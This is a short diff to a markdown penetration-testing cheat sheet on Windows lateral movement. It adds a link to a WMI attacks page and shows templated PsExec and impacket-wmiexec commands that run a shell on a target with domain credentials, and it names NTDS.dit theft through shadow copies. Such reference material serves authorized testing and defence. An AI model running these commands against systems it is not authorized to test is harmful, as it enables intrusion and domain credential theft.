@@ -70,7 +70,7 @@ PsExec.exe \\<TARGET_IP> -u <DOMAIN>\<USERNAME> -p <PASSWORD> -s cmd
 
 ## 3. WMI & CIM (Port `135` + Dynamic)
 
-`wmiexec` executes via `Win32_Process.Create()` without creating a service.
+`wmiexec` executes via `Win32_Process.Create()` without creating a service. For the full WMI reference (Event Subscriptions, `mofcomp`, `SharpWMI`, `Win32_ShadowCopy` `NTDS.dit`, `COR_PROFILER`, and Sysmon/Splunk hunting), see [WMI Attacks](../windows-privesc/wmi-attacks.md).
 
 ```bash
 impacket-wmiexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
